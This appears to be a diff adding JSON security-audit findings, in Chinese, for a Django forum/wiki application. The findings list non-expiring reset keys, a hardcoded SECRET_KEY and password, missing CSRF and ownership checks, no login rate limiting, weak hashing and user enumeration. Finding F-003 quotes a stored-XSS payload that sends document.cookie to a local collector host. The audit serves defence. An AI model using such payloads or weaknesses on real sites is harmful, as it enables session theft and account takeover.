+      "verdict": "代码确证+端点可达",
+      "dyn": "GET /account/password/reset/<任意key>/=403(可反复尝试, 无 single-use 语义)",
+      "code": "models.py:389-396 Register 无 expire/used 字段; views.py:201-223 命中后不失效; expiration_days 仅模板变量"
+    },
+    {
+      "id": "F-025",
+      "sev": "high",
+      "verdict": "动态确认(端点/调试)+代码确证",
+      "dyn": "GET /xmlrpc/=200 且 XMLRPC_DEBUG 生效; POST 空体=200",
+      "code": "settings.py:79 SECRET_KEY; :49 PASSWORD='123456'; :162 XMLRPC_DEBUG=True; xmlrpc/views.py:82-83 print raw_post_data"
+    },
+    {
+      "id": "F-002",
+      "sev": "medium",
+      "verdict": "代码确证+仅登录校验已动态确认, 未实测跨用户改写",
+      "dyn": "GET /wiki/post/9/editAJAX/=302→登录; /wiki/post/14/editAJAX/=302",
+      "code": "wiki/views.py:447-467 仅 @login_required, 不比对 post.user"
+    },
+    {
+      "id": "F-007",
+      "sev": "medium",
+      "verdict": "代码确证+端点可达",
+      "dyn": "GET /xmlrpc/=200 方法表; POST 空体被调度",
+      "code": "ylinux_xmlrpc.py:47-58 delete_topic 不校验 topic.user; :60-69 delete_all_topic"
+    },
+    {
+      "id": "F-008",
+      "sev": "medium",
+      "verdict": "动态确认",
+      "dyn": "GET /account/login/ 表单无 csrfmiddlewaretoken; 无 token POST /account/login/ajax/、/account/password/reset/、/xmlrpc/ 均被业务处理(非403)",
+      "code": "settings.py:98-104 无 CsrfMiddleware; xmlrpc/views.py:73 @csrf_exempt"
+    },
+    {
+      "id": "F-010",
+      "sev": "medium",
+      "verdict": "动态确认无鉴权门(404 而非 302)+代码确证, 实例无附件样本",
+      "dyn": "HEAD /ydata/attachment/{1,4,5,6,7}/download/=404(直接进视图); GET /ydata/attachment/{1,2,3}/=404 'No Attachment matches'; /ymedia/ydata/ 无 attachments 目录",
+      "code": "ydata/views.py:117 无装饰器直读文件; :102 show_attachment 同"
+    },
+    {
+      "id": "F-020",
+      "sev": "medium",
+      "verdict": "动态确认",
+      "dyn": "POST /account/login/ajax/?username=admin&password=wrong1 / wrong2 均 200 '用户名或密码错误', 无 429/锁定/验证码",
+      "code": "account/views.py:228-246、24-49 无限速计数/锁定/延时"
+    },
+    {
+      "id": "F-016",
+      "sev": "medium",
+      "verdict": "代码确证",
+      "dyn": "POST /account/login/ajax/ 登录校验路径可达",
+      "code": "models.py:228-234 sha1 单轮 + 5 位盐(random.random()); :243-249 md5 空盐兼容"
+    },
+    {
+      "id": "F-014",
+      "sev": "medium",
+      "verdict": "代码确证+部分动态(POST body 不可控)",
+      "dyn": "POST /account/password/reset/、/account/register/ 均 200 表单必填分支; GET /account/1/=200(存在) vs /account/99999/=500 NameError(不存在)",
+      "code": "views.py:73-83、91、179-180 分支文案不同; templates/account/password_reset_request.html:5-13"
+    },
+    {
+      "id": "F-015",
+      "sev": "medium",
+      "verdict": "代码确证+端点可达, 未 multipart 回显",
+      "dyn": "POST /lab/uploadsf=500 IndexError(进入处理逻辑, 响应拼装前中断)",
+      "code": "ylab/views.py:32-33 attachment.name 零转义进入 <script> 上下文"
+    },
+    {
+      "id": "F-018",
+      "sev": "medium",
+      "verdict": "代码确证",
+      "dyn": "ajax_login 对存在/不存在用户均返回同一文案(未区分); Web login 的未激活分支为 403 差异化",
+      "code": "views.py:39-40、243-244 HttpResponseForbidden('用户未被激活…') vs 200 一般错误"
+    },
+    {
+      "id": "F-003",
+      "sev": "medium",
+      "verdict": "动态强确认",
+      "dyn": "GET /wiki/post/13/ 原样输出 <script>new Image().src='//127.0.0.1:9011/xss06?c='+encodeURIComponent(document.cookie)</script>; /wiki/topic/13/ajax_show_posts/ 同; /wiki/post/news/ RSS description 含未过滤 HTML",
+      "code": "render_post 使用 body_html + |safe"
+    }
+  ]
+}
